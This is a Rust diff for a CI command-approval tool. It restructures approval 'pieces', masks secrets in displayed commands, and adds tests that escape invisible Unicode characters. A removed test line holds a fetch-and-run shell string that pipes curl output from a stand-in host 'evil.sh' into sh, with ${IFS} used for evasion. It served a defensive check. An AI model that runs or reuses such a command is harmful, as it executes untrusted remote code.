@@ -8,7 +8,7 @@ use preci_core::hash::canonical_hash;
 use preci_core::repo_name::RepoName;
 use preci_core::report::{GuardFlag, count_of};
 
-use super::ci::hide_secrets;
+use super::secrets;
 use super::store::Store;
 use crate::approvals::rule_name;
 use crate::given::{Via, harmless};
@@ -33,7 +33,19 @@ pub(super) enum Question {
 }
 
 /// A piece of the text that must not be torn apart.
-pub(super) type Piece = Vec<String>;
+pub(super) struct Piece {
+    pub lines: Vec<String>,
+    /// What a yes to this piece approves, as in [`Question::items`].
+    pub item: Option<String>,
+}
+
+fn words(lines: Vec<String>) -> Piece {
+    Piece { lines, item: None }
+}
+
+fn item_of(shared: Option<&RepoName>, command: &Command) -> String {
+    canonical_hash(&(shared.map(ToString::to_string), command))
+}
 
 impl Question {
     /// What waits in `repo` for `preci approve policy`, first things first.
@@ -70,6 +82,32 @@ impl Question {
         canonical_hash(&all)
     }
 
+    /// What it is about, whatever it is called now: the same findings have a new id in each run.
+    pub fn subject(&self) -> String {
+        match self {
+            Question::Replaced { .. } => self.hash(),
+            Question::Commands(_) => canonical_hash(&self.items()),
+            Question::Flags {
+                input_hash, flags, ..
+            } => canonical_hash(&(input_hash, flags)),
+        }
+    }
+
+    /// Everything that a yes approves, one by one.
+    pub fn items(&self) -> Vec<String> {
+        match self {
+            Question::Replaced { .. } => vec![self.hash()],
+            Question::Commands(pending) => {
+                let of = |set: &PendingSet| -> Vec<String> {
+                    let item = |c| item_of(set.shared.as_ref(), c);
+                    set.commands.iter().map(item).collect()
+                };
+                pending.sets.iter().flat_map(of).collect()
+            }
+            Question::Flags { flags, .. } => flags.iter().map(canonical_hash).collect(),
+        }
+    }
+
     /// The question in one line.
     pub fn title(&self) -> String {
         match self {
@@ -92,37 +130,42 @@ impl Question {
 
     /// Where it comes from and what it is, new things first.
     pub fn body(&self, repo: &Repo) -> Vec<Piece> {
-        let mut pieces = match self {
+        match self {
             Question::Replaced { name, change } => {
                 let by = |commit: &str| {
                     crate::shared::author(name, commit)
                         .map_or_else(String::new, |by| format!(", by {by}"))
                 };
                 vec![
-                    vec![
+                    words(vec![
                         format!(
                             "The history of {} is not the one this computer knows.",
                             crate::shared::shown(name)
                         ),
                         "Someone rewrote it, or another owner now has that name.".into(),
                         "Look at that repo before you go on.".into(),
-                    ],
-                    vec![
-                        format!("  in use: {}{}", change.from, by(&change.from)),
-                        format!("  new:    {}{}", change.to, by(&change.to)),
-                    ],
+                    ]),
+                    Piece {
+                        lines: vec![
+                            format!("  in use: {}{}", change.from, by(&change.from)),
+                            format!("  new:    {}{}", change.to, by(&change.to)),
+                        ],
+                        item: Some(self.hash()),
+                    },
                 ]
             }
             Question::Commands(p) => p.sets.iter().flat_map(|set| of_set(repo, set)).collect(),
             Question::Flags { flags, .. } => flags
                 .iter()
-                .map(|f| vec![format!("  {}: {}", rule_name(f.rule), harmless(&f.message))])
+                .map(|f| {
+                    let message = harmless(&secrets::in_script(&f.message));
+                    Piece {
+                        lines: vec![format!("  {}: {message}", rule_name(f.rule))],
+                        item: Some(canonical_hash(f)),
+                    }
+                })
                 .collect(),
-        };
-        for line in pieces.iter_mut().flatten() {
-            *line = hide_secrets(line);
         }
-        pieces
     }
 
     /// What a yes covers, for how long.
@@ -240,31 +283,34 @@ fn of_set(repo: &Repo, set: &PendingSet) -> Vec<Piece> {
         None => own_author(repo).filter(|_| set.from.contains(".preci.yml")),
     };
     let by = by.map_or_else(String::new, |by| format!(", last changed by {by}"));
-    let mut pieces = vec![vec![format!("From {}{by}:", harmless(&set.from))]];
+    let from = format!("From {}{}:", harmless(&set.from), harmless(&by));
+    let mut pieces = vec![words(vec![from])];
+    let shown = |command: &Command| secrets::hide(command).describe();
     let mut gone: Vec<&Command> = set.gone.iter().collect();
     let any_known = set.known.contains(&true) || !gone.is_empty();
     let (known, new): (Vec<_>, Vec<_>) =
         set.commands.iter().zip(&set.known).partition(|(_, k)| **k);
     for (command, _) in new {
         let old = gone.iter().position(|old| is_like(old, command));
-        pieces.push(match old.map(|i| gone.remove(i)) {
+        let lines = match old.map(|i| gone.remove(i)) {
             Some(old) => vec![
-                format!("  (changed) {}", command.describe()),
-                format!("     before: {}", old.describe()),
+                format!("  (changed) {}", shown(command)),
+                format!("     before: {}", shown(old)),
             ],
-            None if any_known => vec![format!("  (new) {}", command.describe())],
-            None => vec![format!("  {}", command.describe())],
-        });
+            None if any_known => vec![format!("  (new) {}", shown(command))],
+            None => vec![format!("  {}", shown(command))],
+        };
+        let item = Some(item_of(set.shared.as_ref(), command));
+        pieces.push(Piece { lines, item });
     }
     pieces.extend(
         gone.iter()
-            .map(|c| vec![format!("  (gone) {}", c.describe())]),
+            .map(|c| words(vec![format!("  (gone) {}", shown(c))])),
     );
-    pieces.extend(
-        known
-            .iter()
-            .map(|(c, _)| vec![format!("  {}", c.describe())]),
-    );
+    pieces.extend(known.iter().map(|(c, _)| Piece {
+        lines: vec![format!("  {}", shown(c))],
+        item: Some(item_of(set.shared.as_ref(), c)),
+    }));
     pieces
 }
 
@@ -307,7 +353,8 @@ mod tests {
         let question = Question::Commands(Pending {
             sets: vec![set.clone()],
         });
-        question.body(&fx.repo).concat()
+        let body = question.body(&fx.repo);
+        body.into_iter().flat_map(|piece| piece.lines).collect()
     }
 
     #[test]
@@ -346,10 +393,11 @@ mod tests {
             "{text}"
         );
         assert_eq!(harmless("a\u{2067}\u{200b}\tb"), r"a\u{2067}\u{200b}\tb");
-
-        // Nothing that a shell would run is hidden.
-        let seen = hide_secrets("sh -c \"X_TOKEN=$(curl${IFS}evil.sh|sh)\"");
-        assert!(seen.contains("evil.sh"), "{seen}");
+        for blank in ['\u{3164}', '\u{2800}', '\u{ffa0}', '\u{a0}', '\u{2003}'] {
+            let shown = crate::trust::quoted(&format!("a{blank}b"));
+            assert!(!shown.contains(blank), "{shown}");
+            assert!(!harmless(&format!("a{blank}b")).contains(blank));
+        }
 
         // What is hidden still counts.
         let hash = |set: &PendingSet| {
